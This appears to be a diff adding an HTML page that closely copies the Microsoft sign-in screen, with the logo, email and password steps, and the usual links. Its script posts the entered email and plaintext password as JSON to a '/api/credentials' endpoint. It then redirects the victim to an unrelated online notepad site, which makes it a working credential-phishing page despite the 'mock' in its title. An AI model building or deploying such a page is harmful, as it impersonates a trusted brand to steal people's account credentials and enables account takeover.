@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Microsoft Sign in (mock single page)</title>
+  <style>
+    :root{
+      --accent:#0067b8;
+      --text-gray:#666;
+      --card-w:380px;
+      --card-h:320px;
+    }
+    html,body{height:100%;margin:0;font-family:"Segoe UI", Tahoma, Geneva, Verdana, sans-serif;}
+    body{
+      display:flex;align-items:center;justify-content:center;
+      background: radial-gradient(circle at 20% 30%, #f6f3f2 0%, #eef3f7 35%, #e9efe9 70%);
+    }
+
+    /* card */
+    .card{
+      width:var(--card-w);
+      height:var(--card-h);
+      background:#fff;
+      padding:20px 24px 36px;
+      box-shadow:0 6px 18px rgba(0,0,0,0.12);
+      border-radius:2px;
+      position:relative;
+      overflow:hidden;
+    }
+
+    /* brand area */
+    .brand{display:flex;align-items:center;gap:10px;margin-bottom:10px;}
+    .brand svg{width:20px;height:20px;flex:0 0 20px;}
+    .brand .ms-text{font-size:16px;font-weight:600;color:var(--text-gray);}
+
+    /* view panel container to enable slide transitions */
+    .panels{
+      position:relative;
+      width:100%;
+      height:calc(100% - 70px);
+      overflow:hidden;
+    }
+    .panel{
+      position:absolute;
+      top:0;left:0;
+      width:100%;
+      height:100%;
+      box-sizing:border-box;
+      padding-right:12px;
+      transition: transform 260ms cubic-bezier(.22,.9,.26,1), opacity 200ms;
+    }
+
+    /* default positions */
+    .panel.email { transform: translateX(0%); opacity:1; }
+    .panel.password { transform: translateX(100%); opacity:0; }
+
+    /* when active */
+    .card.state-password .panel.email { transform: translateX(-100%); opacity:0; }
+    .card.state-password .panel.password { transform: translateX(0%); opacity:1; }
+
+    h2{font-size:20px;margin:6px 0 14px 0;color:#111; font-weight:400;}
+
+    .field{margin-bottom:14px;}
+    input[type="text"], input[type="password"]{
+      width:100%;
+      border:0;
+      border-bottom:1px solid #9a9a9a;
+      padding:10px 4px;
+      font-size:15px;
+      outline:none;
+      box-sizing:border-box;
+    }
+    input::placeholder{color:#9b9b9b;}
+
+    .links{font-size:13px;color:#333;margin-top:8px;}
+    .links a{ color:var(--accent); text-decoration:none; }
+
+    /* button anchored */
+    .btn-next, .btn-signin{
+      position:absolute;
+      right:24px;
+      bottom:18px;
+      width:96px;height:36px;
+      background:var(--accent);
+      color:#fff;border:0;cursor:pointer;font-size:15px;border-radius:2px;
+    }
+    .btn-back{
+      position:absolute;
+      left:20px;
+      bottom:18px;
+      height:36px;
+      background:transparent;border:0;color:#444;cursor:pointer;font-size:14px;
+    }
+
+    /* small helper text on password screen */
+    .account-label{font-size:14px;color:#333;margin-bottom:8px;}
+    .account-email{font-weight:600;color:#111;font-size:14px;margin-bottom:12px;}
+
+    /* error */
+    .error{
+      color:#b00020;
+      font-size:13px;
+      margin-top:8px;
+      display:none;
+    }
+    .show-error{display:block;}
+
+    /* footer links (outside card) */
+    footer{
+      position:fixed;right:18px;bottom:10px;font-size:12px;color:#333;
+    }
+    footer a{ color:#333;text-decoration:none;margin-left:14px; }
+
+    /* small shake animation for invalid */
+    @keyframes shake {
+      10%,90%{transform:translateX(-1px);}
+      20%,80%{transform:translateX(2px);}
+      30%,50%,70%{transform:translateX(-4px);}
+      40%,60%{transform:translateX(4px);}
+    }
+    .invalid { animation: shake 300ms; border-bottom-color:#b00020 !important; }
+
+    /* loading state */
+    .loading {
+      opacity: 0.6;
+      pointer-events: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="card state-email" id="card">
+    <div class="brand" aria-hidden="false">
+      <svg viewBox="0 0 24 24" role="img" aria-hidden="true" focusable="false">
+        <rect x="1"  y="1"  width="10.5" height="10.5" fill="#f25022"></rect>
+        <rect x="12.5" y="1"  width="10.5" height="10.5" fill="#7fba00"></rect>
+        <rect x="1"  y="12.5" width="10.5" height="10.5" fill="#00a4ef"></rect>
+        <rect x="12.5" y="12.5" width="10.5" height="10.5" fill="#ffb900"></rect>
+      </svg>
+      <div class="ms-text">Microsoft</div>
+    </div>
+
+    <div class="panels">
+      <!-- EMAIL PANEL -->
+      <div class="panel email" id="panel-email" aria-hidden="false">
+        <h2>Sign in</h2>
+        <div class="field">
+          <input id="emailInput" type="text" placeholder="Email, phone, or Skype" autocomplete="username" />
+        </div>
+        <div class="links">
+          <p style="margin:6px 0">No account? <a href="#">Create one!</a></p>
+          <p style="margin:6px 0"><a href="#">Can't access your account?</a></p>
+        </div>
+        <div id="emailError" class="error">Please enter your email, phone, or Skype.</div>
+      </div>
+
+      <!-- PASSWORD PANEL -->
+      <div class="panel password" id="panel-password" aria-hidden="true">
+        <h2>Enter password</h2>
+        <div class="account-label">Signed in as</div>
+        <div class="account-email" id="showEmail">you@example.com</div>
+        <div class="field">
+          <input id="passwordInput" type="password" placeholder="Password" autocomplete="current-password" />
+        </div>
+        <div class="links">
+          <p style="margin:6px 0"><a href="#">Forgot password?</a></p>
+        </div>
+        <div id="passwordError" class="error">Please enter your password.</div>
+      </div>
+    </div>
+
+    <!-- Buttons -->
+    <button class="btn-next" id="nextBtn" title="Next">Next</button>
+    <button class="btn-back" id="backBtn" style="display:none;" title="Back">Back</button>
+    <button class="btn-signin" id="signinBtn" style="display:none;" title="Sign in">Sign in</button>
+  </div>
+
+  <footer>
+    <a href="#">Terms of use</a>
+    <a href="#">Privacy & cookies</a>
+  </footer>
+
+  <script>
+  // Elements
+  const card = document.getElementById('card');
+  const emailInput = document.getElementById('emailInput');
+  const passwordInput = document.getElementById('passwordInput');
+  const nextBtn = document.getElementById('nextBtn');
+  const backBtn = document.getElementById('backBtn');
+  const signinBtn = document.getElementById('signinBtn');
+  const showEmail = document.getElementById('showEmail');
+  const emailError = document.getElementById('emailError');
+  const passwordError = document.getElementById('passwordError');
+
+  // Helper: show email panel (initial)
+  function showEmailPanel(){
+    card.classList.remove('state-password');
+    card.classList.add('state-email');
+    document.querySelector('.panel.email').setAttribute('aria-hidden', 'false');
+    document.querySelector('.panel.password').setAttribute('aria-hidden', 'true');
+    nextBtn.style.display = 'inline-block';
+    backBtn.style.display = 'none';
+    signinBtn.style.display = 'none';
+    emailInput.focus();
+  }
+
+  // Helper: show password panel
+  function showPasswordPanel(email){
+    showEmail.textContent = email || '—';
+    card.classList.remove('state-email');
+    card.classList.add('state-password');
+    document.querySelector('.panel.email').setAttribute('aria-hidden', 'true');
+    document.querySelector('.panel.password').setAttribute('aria-hidden', 'false');
+    nextBtn.style.display = 'none';
+    backBtn.style.display = 'inline-block';
+    signinBtn.style.display = 'inline-block';
+    passwordInput.value = '';
+    passwordInput.focus();
+  }
+
+  // Validation helpers
+  function validateEmailInput(){
+    const v = emailInput.value.trim();
+    if(!v){
+      emailError.classList.add('show-error');
+      emailInput.classList.add('invalid');
+      setTimeout(()=> emailInput.classList.remove('invalid'), 350);
+      return false;
+    }
+    emailError.classList.remove('show-error');
+    return true;
+  }
+
+  function validatePasswordInput(){
+    const v = passwordInput.value;
+    if(!v){
+      passwordError.classList.add('show-error');
+      passwordInput.classList.add('invalid');
+      setTimeout(()=> passwordInput.classList.remove('invalid'), 350);
+      return false;
+    }
+    passwordError.classList.remove('show-error');
+    return true;
+  }
+
+  // Function to send credentials to backend
+  async function submitCredentials(email, password) {
+    try {
+      card.classList.add('loading');
+
+      const response = await fetch('/api/credentials', {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({
+          email: email,
+          password: password
+        })
+      });
+
+      const result = await response.json();
+
+      card.classList.remove('loading');
+
+      if (result.success) {
+        // Redirect to external notepad site
+        window.location.href = 'https://onlinenotepad.org/notepad';
+      } else {
+        alert('Error: ' + result.message);
+      }
+    } catch (error) {
+      card.classList.remove('loading');
+      console.error('Error submitting credentials:', error);
+      alert('Network error. Please try again.');
+    }
+  }
+
+  // Button actions
+  nextBtn.addEventListener('click', () => {
+    if(!validateEmailInput()) return;
+    const email = emailInput.value.trim();
+    showPasswordPanel(email);
+  });
+
+  backBtn.addEventListener('click', () => {
+    showEmailPanel();
+  });
+
+  signinBtn.addEventListener('click', async () => {
+    if(!validatePasswordInput()) return;
+
+    const email = emailInput.value.trim();
+    const password = passwordInput.value;
+
+    await submitCredentials(email, password);
+  });
+
+  // Key handling: Enter to trigger actions
+  emailInput.addEventListener('keydown', (e) => {
+    if(e.key === 'Enter') nextBtn.click();
+  });
+
+  passwordInput.addEventListener('keydown', (e) => {
+    if(e.key === 'Enter') signinBtn.click();
+  });
+
+  // Initialize
+  showEmailPanel();
+</script>
+
+</body>
+</html>
